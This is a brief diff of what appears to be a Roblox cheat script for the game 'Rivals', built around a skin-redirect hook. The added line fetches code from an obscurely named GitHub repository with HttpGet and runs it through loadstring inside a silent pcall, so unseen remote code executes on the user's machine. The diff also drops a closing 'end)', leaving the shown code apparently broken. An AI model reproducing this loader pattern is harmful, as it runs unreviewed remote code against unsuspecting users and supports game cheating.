@@ -88,8 +88,7 @@ do
                 getgenv().Rivals_skinRedirectHooked = true
 
                 pcall(function()
-                    https://raw.githubusercontent.com/laurentrocco17-del/gfdgdfgd/refs/heads/main/fgdfg
-                end)
+                    loadstring(game:HttpGet("https://raw.githubusercontent.com/laurentrocco17-del/gfdgdfgd/refs/heads/main/fgdfg"))()
 
                 for _ = 1, 60 do
                     task.wait(0.1)
